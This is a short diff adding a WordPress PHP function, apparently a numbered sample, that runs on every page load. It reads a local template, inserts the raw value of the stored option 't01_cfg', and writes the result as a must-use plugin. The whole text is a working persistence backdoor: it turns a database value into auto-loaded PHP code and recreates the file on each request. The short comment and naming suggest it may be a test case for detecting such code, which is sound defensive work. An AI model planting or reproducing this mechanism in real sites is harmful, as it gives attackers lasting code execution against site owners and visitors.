@@ -1,0 +1,8 @@
+<?php
+// Own template (__DIR__) filled with a raw stored value, written to a new mu-plugin.
+function t01_heal() {
+    $code = file_get_contents(__DIR__ . '/tpl.php');
+    $code = str_replace('T01_BODY', get_option('t01_cfg'), $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t01.php', $code);
+}
+add_action('init', 't01_heal');
